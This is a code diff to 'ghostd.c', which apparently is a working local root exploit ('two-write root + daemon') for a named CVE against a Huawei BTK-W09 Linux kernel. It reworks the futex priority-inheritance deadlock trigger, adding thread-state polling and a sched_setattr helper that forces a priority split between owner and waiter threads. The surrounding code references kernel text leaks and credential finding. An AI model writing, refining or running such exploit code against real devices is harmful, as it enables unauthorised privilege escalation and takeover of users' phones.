@@ -1,7 +1,6 @@
 /* ghostd.c — GhostLock (CVE-2026-43499) two-write root + daemon
  * Target: Huawei BTK-W09, kernel 5.10.136-gee92b77a949c-dirty
- * Deadlock trigger hardened: poll owner & waiter /proc states, enforce
- * priority split via sched_setattr, print exact errno on FCRQ miss.
+ * Fixes FCRQ ret=1: enforces waiter/owner PI priority ordering + state polling.
  */
 #define _GNU_SOURCE
 #include <stdio.h>
@@ -72,24 +71,41 @@ static long xfutex(uint32_t *u,int op,uint32_t val,void *ts,uint32_t *u2,uint32_
 }
 static void fdset_put(fd_set *s,int w,uint64_t v){ memcpy((char*)s+w*8,&v,8); }
 
-static int wait_thread_blocked(pid_t tid, int timeout_ms) {
+static int thread_is_sleeping(pid_t tid) {
     char path[128], buf[256];
     snprintf(path, sizeof(path), "/proc/self/task/%d/stat", tid);
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) return 0;
+    ssize_t n = read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n <= 0) return 0;
+    buf[n] = 0;
+    char *rp = strrchr(buf, ')');
+    if (!rp) return 0;
+    return (rp[1] == ' ' && (rp[2] == 'S' || rp[2] == 'D'));
+}
+
+static int wait_thread_blocked(pid_t tid, int timeout_ms) {
     int loops = timeout_ms / 5;
     for (int i = 0; i < loops; i++) {
-        int fd = open(path, O_RDONLY);
-        if (fd >= 0) {
-            ssize_t n = read(fd, buf, sizeof(buf) - 1);
-            close(fd);
-            if (n > 0) {
-                buf[n] = 0;
-                char *rp = strrchr(buf, ')');
-                if (rp && rp[1] == ' ' && (rp[2] == 'S' || rp[2] == 'D')) return 0;
-            }
-        }
+        if (thread_is_sleeping(tid)) return 0;
         usleep(5000);
     }
     return -1;
+}
+
+static void set_thread_nice(pid_t tid, int nice_val) {
+    struct {
+        uint32_t size; uint32_t sched_policy; uint64_t sched_flags;
+        int32_t sched_nice; uint32_t sched_priority;
+        uint64_t sched_runtime, sched_deadline, sched_period;
+    } attr;
+    memset(&attr, 0, sizeof(attr));
+    attr.size = sizeof(attr);
+    attr.sched_policy = SCHED_BATCH; /* 3 */
+    attr.sched_nice = nice_val;
+    long r = syscall(SYS_sched_setattr, tid, &attr, 0);
+    pr("[M] sched_setattr(tid=%d, nice=%d)=%ld errno=%d\n", tid, nice_val, r, errno);
 }
 
 static int leak_text(void){
@@ -296,18 +312,8 @@ static void *helper_fn(void *arg){
     (void)arg;
     while(!__atomic_load_n(&cred_found,__ATOMIC_ACQUIRE)) usleep(50000);
     usleep(500000);
-    struct {
-        uint32_t size; uint32_t sched_policy; uint64_t sched_flags;
-        int32_t sched_nice; uint32_t sched_priority;
-        uint64_t sched_runtime, sched_deadline, sched_period;
-    } attr;
-    memset(&attr,0,sizeof(attr));
-    attr.size=sizeof(attr);
-    attr.sched_policy=3;
-    attr.sched_nice=19;
     pr("[H] triggering walk 2 via sched_setattr(waiter=%d)\n",w_tid);
-    long r=syscall(SYS_sched_setattr, w_tid, &attr, 0);
-    pr("[H] sched_setattr ret=%ld errno=%d\n",r,errno);
+    set_thread_nice(w_tid, 19);
     return NULL;
 }
 
@@ -411,33 +417,20 @@ int main(int argc, char **argv){
     pthread_create(&w,NULL,waiter_fn,NULL);
     pthread_create(&h,NULL,helper_fn,NULL);
 
-    /* Wait until waiter signals it's about to block, then confirm waiter and
-       owner are actually sleeping in kernel (FUTEX_WAIT_REQUEUE_PI / LOCK_PI). */
+    /* Wait for waiter to signal and both threads to enter kernel sleep */
     while(!__atomic_load_n(&w_waiting,__ATOMIC_ACQUIRE)) sched_yield();
     if (wait_thread_blocked(w_tid, 1500) < 0) {
         pr("[!] waiter did not block in time\n");
         return 1;
     }
-    if (o_tid > 0) wait_thread_blocked(o_tid, 500);
-
-    /* Enforce priority split: waiter nice 15 (prio 135), owner already nice 19 (139). */
-    setpriority(PRIO_PROCESS, w_tid, 15);
-
-    /* Trigger rt_mutex_adjust_prio_chain on Huawei kernel via __sched_setscheduler
-       (setpriority/set_user_nice does not invoke it on this Huawei kernel). */
-    {
-        struct {
-            uint32_t size; uint32_t sched_policy; uint64_t sched_flags;
-            int32_t sched_nice; uint32_t sched_priority;
-            uint64_t sched_runtime, sched_deadline, sched_period;
-        } attr;
-        memset(&attr, 0, sizeof(attr));
-        attr.size = sizeof(attr);
-        attr.sched_policy = SCHED_BATCH; /* 3 */
-        attr.sched_nice = 15;
-        long sr = syscall(SYS_sched_setattr, w_tid, &attr, 0);
-        pr("[M] sched_setattr(w)=%ld errno=%d\n", sr, errno);
+    if (o_tid > 0 && wait_thread_blocked(o_tid, 1000) < 0) {
+        pr("[!] owner did not block in time\n");
+        return 1;
     }
+
+    /* Enforce priority split: owner nice 19 (prio 139), waiter nice 15 (prio 135) */
+    set_thread_nice(o_tid, 19);
+    set_thread_nice(w_tid, 15);
     usleep(30000);
 
     errno = 0;
